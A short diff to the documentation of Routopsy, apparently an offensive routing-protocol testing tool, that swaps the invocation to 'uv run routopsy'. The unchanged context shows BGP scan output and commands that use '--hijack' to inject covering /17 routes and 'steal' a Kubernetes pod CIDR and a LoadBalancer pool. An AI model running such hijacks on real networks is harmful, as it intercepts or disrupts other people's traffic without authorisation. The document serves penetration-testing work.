@@ -38,7 +38,7 @@ Routopsy flags it as a likely Kubernetes/CNI node, calling out Calico's default
 `64512` by name:
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol bgp --scan --scan-timeout 20
+sudo -E uv run routopsy --interface eth0 --protocol bgp --scan --scan-timeout 20
 ```
 ```
 [+] BGP speaker 10.80.80.254 (AS 64513), router-id 10.80.80.254
@@ -61,11 +61,11 @@ advertises. `--hijack` automates that.
 
 ```bash
 # Steal a pod CIDR: inject the two covering /17s (both beat the cluster's /16).
-sudo .venv/bin/python main.py --interface eth0 --protocol bgp \
+sudo -E uv run routopsy --interface eth0 --protocol bgp \
      --hijack 10.244.0.0/16 --target 10.80.80.1 --scan-timeout 20
 
 # Steal a LoadBalancer pool the same way.
-sudo .venv/bin/python main.py --interface eth0 --protocol bgp \
+sudo -E uv run routopsy --interface eth0 --protocol bgp \
      --hijack 192.0.2.0/24 --target 10.80.80.1 --scan-timeout 20
 ```
 
